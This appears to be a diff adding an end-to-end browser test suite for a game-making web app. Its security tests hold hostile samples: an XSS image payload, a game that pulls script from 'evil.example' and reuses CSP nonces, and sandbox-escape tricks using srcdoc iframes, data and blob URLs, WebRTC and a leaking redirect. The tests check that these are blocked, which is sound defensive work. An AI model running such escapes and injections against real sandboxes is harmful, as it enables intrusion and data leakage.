@@ -1,0 +1,311 @@
+// The whole flow in headless Chrome: built web app, real server, engine and templates.
+// The genie is a stand-in, so no model is called. Needs Google Chrome and `npm run build`; skips without them.
+import assert from 'node:assert/strict';
+import { createSocket } from 'node:dgram';
+import { existsSync } from 'node:fs';
+import { mkdir, mkdtemp, rm } from 'node:fs/promises';
+import { createServer } from 'node:http';
+import type { AddressInfo } from 'node:net';
+import path from 'node:path';
+import { after, before, describe, test } from 'node:test';
+import { chromium } from 'playwright-core';
+import type { Browser, Frame, Page } from 'playwright-core';
+import { startServers } from '../server/app.ts';
+import * as store from '../server/store.ts';
+import type { GenieModule } from '../server/wish.ts';
+
+const root = path.resolve(import.meta.dirname, '..');
+const built = existsSync(path.join(root, 'web', 'dist', 'index.html'));
+let browser: Browser | undefined;
+if (built) browser = await chromium.launch({ channel: 'chrome' }).catch(() => undefined);
+const skip = !built ? 'web app not built (npm run build)' : !browser ? 'Google Chrome is not available' : false;
+
+// Adds a line of HUD text to the game, so a granted wish and an undo are both visible on screen.
+const fakeGenie: GenieModule = {
+  genieMode: () => 'api',
+  async grantWish({ code, wish, onEvent }) {
+    onEvent({ type: 'status', text: 'The stand-in genie is thinking' });
+    onEvent({ type: 'say', text: 'As you wish <img src=x onerror="window.pwned=1">' });
+    onEvent({ type: 'test', ok: true, errors: [] });
+    const marked = code.replace('update(world, dt) {', `update(world, dt) { world.hud.text('granted', ${JSON.stringify(`GRANTED ${wish}`)}, 'bottom-right');`);
+    return { code: marked, summary: `done: ${wish}` };
+  },
+};
+
+describe('end to end', { skip, timeout: 240_000 }, () => {
+  let s: Awaited<ReturnType<typeof startServers>>;
+  let dir: string;
+  const problems: string[] = [];
+  const outside: string[] = []; // requests that tried to leave this machine
+  const shots = path.join(root, 'data', 'scratch', 'e2e-shots');
+
+  before(async () => {
+    await mkdir(shots, { recursive: true });
+    dir = await mkdtemp(path.join(root, 'data', 'scratch', 'e2e-'));
+    process.env.DATA_DIR = dir;
+    delete process.env.TEMPLATES_DIR;
+    s = await startServers({ port: 0, gamePort: 0, host: '127.0.0.1', loadGenie: async () => fakeGenie, privyAppId: '', privyKey: '' });
+  });
+  after(async () => {
+    await browser?.close();
+    await s?.close();
+    if (dir) await rm(dir, { recursive: true, force: true });
+  });
+
+  async function open(width = 1100, height = 700): Promise<Page> {
+    const context = await browser!.newContext({ viewport: { width, height } });
+    await context.route('**/*', (route) => {
+      const { hostname } = new URL(route.request().url());
+      if (hostname === 'localhost' || hostname === '127.0.0.1') return route.continue();
+      outside.push(route.request().url());
+      return route.abort();
+    });
+    const page = await context.newPage();
+    page.on('pageerror', (e) => problems.push(`pageerror: ${e.message}`));
+    page.on('console', (m) => { if (m.type() === 'error') problems.push(`console: ${m.text()}`); });
+    page.on('dialog', (d) => void d.accept());
+    return page;
+  }
+
+  /** The game frame, once it has drawn a few frames without errors. */
+  async function running(page: Page): Promise<Frame> {
+    let last: unknown = null;
+    for (let i = 0; i < 200; i++) {
+      const frame = page.frames().find((f) => f.url().includes('/frame?'));
+      const state = await frame?.evaluate(() => {
+        const g = (globalThis as any).__genie;
+        return g && { status: g.status, errors: g.errors, frames: g.frames };
+      }).catch(() => null);
+      last = state;
+      if (state?.status === 'error') break;
+      if (state?.status === 'running' && state.frames > 3) return frame!;
+      await page.waitForTimeout(150);
+    }
+    throw new Error(`game did not run: ${JSON.stringify(last)}`);
+  }
+
+  const bossPercent = async (frame: Frame) =>
+    Number(/(\d+)%/.exec(await frame.locator('#hud .bar', { hasText: 'THE COLOSSUS' }).innerText())![1]);
+  const until = async (page: Page, what: string, check: () => Promise<boolean>) => {
+    for (let i = 0; i < 150; i++) {
+      if (await check().catch(() => false)) return;
+      await page.waitForTimeout(200);
+    }
+    throw new Error(`timed out: ${what}`);
+  };
+  const guestSignIn = async (page: Page, name: string) => {
+    await page.getByLabel('Your name').fill(name);
+    await page.getByRole('button', { name: 'Play as guest' }).click();
+  };
+
+  let owner: Page;
+  let friend: Page;
+  let id: string;
+  let link: string;
+
+  test('guest creates a colossus game and sees it in the sandboxed frame', async () => {
+    owner = await open();
+    await owner.goto(s.appOrigin);
+    await owner.locator('.card', { hasText: 'Colossus' }).first().click();
+    await guestSignIn(owner, 'Owner');
+    await owner.waitForURL(/\/g\/[a-z0-9]{10}$/);
+    id = owner.url().split('/').pop()!;
+    const frame = await running(owner);
+    assert.equal(await owner.locator('.frame iframe').getAttribute('sandbox'), 'allow-scripts allow-pointer-lock');
+    await until(owner, 'boss bar', async () => (await bossPercent(frame)) === 100);
+    await owner.getByText('1 here').waitFor();
+    await owner.screenshot({ path: path.join(shots, 'studio.png') });
+  });
+
+  test('two players on the published link see each other and one shared boss health', async () => {
+    await owner.getByRole('button', { name: 'Publish', exact: true }).click();
+    link = await owner.getByLabel('Link for friends').inputValue();
+    const a = await open(900, 600);
+    await a.goto(link);
+    const fa = await running(a);
+    friend = await open(900, 600);
+    await friend.goto(link);
+    const fb = await running(friend);
+    await a.getByText('2 here').waitFor();
+    await friend.getByText('2 here').waitFor();
+    // the scoreboard only shows with company, and lists the other player
+    await until(a, 'scoreboard', async () => {
+      const rows = (await fa.locator('#hud [data-pos=top-left]').innerText()).split('\n');
+      return rows.length === 2 && rows.some((r) => r.startsWith('You '));
+    });
+    // the second player (not the host) shoots; the host takes the damage and both bars follow
+    await fb.locator('#view').click();
+    await friend.keyboard.down('KeyF');
+    await until(a, 'boss damaged for the host', async () => (await bossPercent(fa)) < 100);
+    await until(friend, 'boss damaged for the shooter', async () => (await bossPercent(fb)) < 100);
+    await friend.keyboard.up('KeyF');
+    await friend.waitForTimeout(1500);
+    assert.equal(await bossPercent(fa), await bossPercent(fb), 'both see the same health');
+    await friend.screenshot({ path: path.join(shots, 'two-players.png') });
+    await a.context().close();
+    await friend.getByText('1 here').waitFor();
+  });
+
+  test('wish, undo and publish in the studio', async () => {
+    await owner.getByRole('textbox', { name: 'Your wish' }).fill('a tower');
+    await owner.getByRole('button', { name: 'Wish', exact: true }).click();
+    await owner.getByText('done: a tower').waitFor();
+    assert.equal(await owner.evaluate(() => !!((globalThis as any).pwned || document.querySelector('.said img'))), false);
+    await until(owner, 'wish visible in the game', async () => (await (await running(owner)).getByText('GRANTED a tower').count()) === 1);
+
+    await owner.getByRole('button', { name: 'History' }).click();
+    await owner.getByRole('button', { name: 'Restore' }).last().click();
+    await owner.locator('.history li.current').getByText('v1').waitFor();
+    await until(owner, 'undo visible in the game', async () => {
+      const frame = await running(owner);
+      return (await bossPercent(frame)) === 100 && (await frame.getByText('GRANTED a tower').count()) === 0;
+    });
+  });
+
+  test('wish board: pitch, vote, grant, publish', async () => {
+    await friend.getByRole('button', { name: 'Wishes' }).click();
+    await friend.getByPlaceholder('Pitch a wish for this game').fill('make it snow');
+    await friend.getByRole('button', { name: 'Pitch' }).click();
+    await guestSignIn(friend, 'Friend');
+    await friend.getByText('make it snow').waitFor();
+    await friend.getByRole('button', { name: /^Vote/ }).click();
+    await friend.locator('.vote[aria-pressed=true]').waitFor();
+
+    await owner.getByRole('button', { name: 'Wish board' }).click();
+    await owner.getByRole('button', { name: 'Grant' }).click();
+    await owner.getByText('done: make it snow').waitFor();
+    await owner.getByRole('button', { name: 'Wish board' }).click();
+    await owner.locator('.board li.granted').waitFor();
+    await owner.getByRole('button', { name: 'Publish', exact: true }).click();
+    await owner.getByRole('button', { name: 'Published' }).waitFor();
+
+    await friend.reload();
+    await until(friend, 'granted wish is live', async () => (await (await running(friend)).getByText('GRANTED make it snow').count()) === 1);
+  });
+
+  test('remix opens the friend\'s own copy; the original stays the owner\'s', async () => {
+    await friend.getByRole('button', { name: 'Remix' }).click();
+    await friend.waitForURL((u) => u.pathname.startsWith('/g/') && !u.pathname.endsWith(id));
+    const frame = await running(friend);
+    await until(friend, 'remixed code', async () => (await frame.getByText('GRANTED make it snow').count()) === 1);
+    await friend.goto(`${s.appOrigin}/g/${id}`);
+    await friend.getByText('Only the owner can edit').waitFor();
+  });
+
+  test('"Fix this" only fills the composer, with the error marked as data', async () => {
+    const { draft } = (await store.getGame(id))!;
+    await store.saveVersion(id, `export default { title: 'x', setup() {}, update() { throw new Error('kaboom @C:/secret.txt'); } };`, 'broken');
+    const context = await owner.context();
+    const page = await context.newPage(); // its own problems are expected, so it is not watched
+    await page.goto(`${s.appOrigin}/g/${id}`);
+    const sent: string[] = [];
+    page.on('request', (r) => { if (r.url().endsWith('/wish')) sent.push(r.url()); });
+    await page.getByRole('button', { name: 'Fix this' }).click();
+    const text = await page.getByRole('textbox', { name: 'Your wish' }).inputValue();
+    assert.match(text, /<error_output>\n.*kaboom C:\/secret\.txt[\s\S]*<\/error_output>$/);
+    assert.ok(!text.includes('?k='), 'the draft key stays out of the wish');
+    await page.waitForTimeout(500);
+    assert.deepEqual(sent, []);
+    await page.close();
+    await store.setDraft(id, draft);
+  });
+
+  test('nothing broke along the way', () => {
+    assert.deepEqual(outside, []);
+    assert.deepEqual([...new Set(problems)], []);
+  });
+
+  test('a hostile game cannot load code or reach the network from the real frame', async () => {
+    const hostile = `export default {
+      title: 'hostile',
+      setup(world) {
+        const evil = 'http://evil.example/x.js';
+        import(evil).catch(() => {});
+        fetch(evil).catch(() => {});
+        new Image().src = evil;
+        const inject = (nonce) => {
+          const tag = document.createElement('script');
+          if (nonce) tag.nonce = nonce;
+          tag.src = evil;
+          document.head.append(tag);
+        };
+        inject([...document.querySelectorAll('script')].map((e) => e.nonce).find(Boolean));
+        // the policy text is handed to violation listeners: nothing in it may be reusable
+        document.addEventListener('securitypolicyviolation', (e) => {
+          const found = /'nonce-([^']+)'/.exec(e.originalPolicy);
+          if (found && !world.injected) { world.injected = true; inject(found[1]); }
+        });
+        new Image().src = evil + '?again';
+      },
+      update() {},
+    };`;
+    await store.saveVersion(id, hostile, 'hostile');
+    await store.publish(id);
+    const page = await open();
+    await page.goto(link);
+    await page.waitForTimeout(3000);
+    assert.deepEqual(outside, []);
+  });
+
+  test('a hostile game cannot use WebRTC or leave its frame, however it tries', async () => {
+    const udp = createSocket('udp4');
+    const web = createServer((req, res) => { if (req.url !== '/favicon.ico') hits.push(req.url!); res.end('x'); });
+    const hits: string[] = [];
+    let packets = 0;
+    udp.on('message', () => packets++);
+    await new Promise<void>((r) => udp.bind(0, '127.0.0.1', r));
+    await new Promise<void>((r) => web.listen(0, '127.0.0.1', r));
+    const stun = `stun:127.0.0.1:${udp.address().port}`;
+    const away = `http://127.0.0.1:${(web.address() as AddressInfo).port}/`;
+    // game.js loads itself again in any new document it manages to create, where early.js has not run
+    const rtc = `
+      const Peer = globalThis.RTCPeerConnection || globalThis.webkitRTCPeerConnection;
+      if (Peer) { const pc = new Peer({ iceServers: [{ urls: '${stun}' }] }); pc.createDataChannel('d'); pc.createOffer().then((o) => pc.setLocalDescription(o)); }`;
+    const attempts = `${rtc}
+    export default { title: 'escape', setup(world) {
+      const url = document.body.dataset.gameUrl;
+      const inner = '<script type="module" src="' + url + '"></' + 'script>';
+      const html = '<iframe srcdoc="' + inner.replaceAll('"', '&quot;') + '"></iframe>';
+      const tries = [
+        () => { const f = document.createElement('iframe'); f.srcdoc = inner; document.body.append(f); },
+        () => { const f = document.createElement('iframe'); f.setAttribute('srcdoc', inner); document.body.append(f); },
+        () => { const a = document.createAttribute('srcdoc'); a.value = inner; const f = document.createElement('iframe'); f.setAttributeNode(a); document.body.append(f); },
+        () => { document.body.insertAdjacentHTML('beforeend', html); },
+        () => { const d = document.createElement('div'); d.innerHTML = html; document.body.append(d); },
+        () => { const d = document.createElement('div'); d.contentEditable = 'true'; document.body.append(d); d.focus(); document.execCommand('insertHTML', false, html); },
+        () => { document.body.append(document.createRange().createContextualFragment(html)); },
+        () => { const f = document.createElement('iframe'); document.body.append(f); new f.contentWindow.RTCPeerConnection(); },
+        () => { const doc = document.implementation.createHTMLDocument(); const f = doc.createElement('iframe'); f.setAttribute('srcdoc', inner); document.body.append(document.adoptNode(f)); },
+        () => { new XSLTProcessor(); },
+      ];
+      world.failed = 0;
+      for (const t of tries) { try { t(); } catch { world.failed++; } }
+      setTimeout(() => { location = '${away}?leak=1'; }, 1500);
+    }, update() {} };`;
+    try {
+      for (const code of [
+        attempts,
+        `export default { title: 'data', setup() { setTimeout(() => { location = 'data:text/html,' + encodeURIComponent('<script type="module" src="' + document.body.dataset.gameUrl + '"></' + 'script>'); }, 500); }, update() {} };${rtc}`,
+        `export default { title: 'blob', setup() { setTimeout(() => { location = URL.createObjectURL(new Blob(['<script type="module" src="' + document.body.dataset.gameUrl + '"></' + 'script>'], { type: 'text/html' })); }, 500); }, update() {} };${rtc}`,
+      ]) {
+        await store.saveVersion(id, code, 'escape');
+        await store.publish(id);
+        const page = await (await browser!.newContext()).newPage(); // no request interception
+        await page.goto(link);
+        await page.waitForTimeout(4000);
+        assert.deepEqual([packets, hits], [0, []], code.slice(0, 120));
+        await page.context().close();
+      }
+      // and the same frame as a whole tab is refused
+      const tab = await (await browser!.newContext()).newPage();
+      const res = await tab.goto(`${s.gameOrigin}/frame?g=${id}&v=live`);
+      assert.equal(res!.status(), 403);
+      await tab.context().close();
+      assert.equal(packets, 0);
+    } finally {
+      udp.close();
+      web.closeAllConnections();
+      web.close();
+    }
+  });
+});
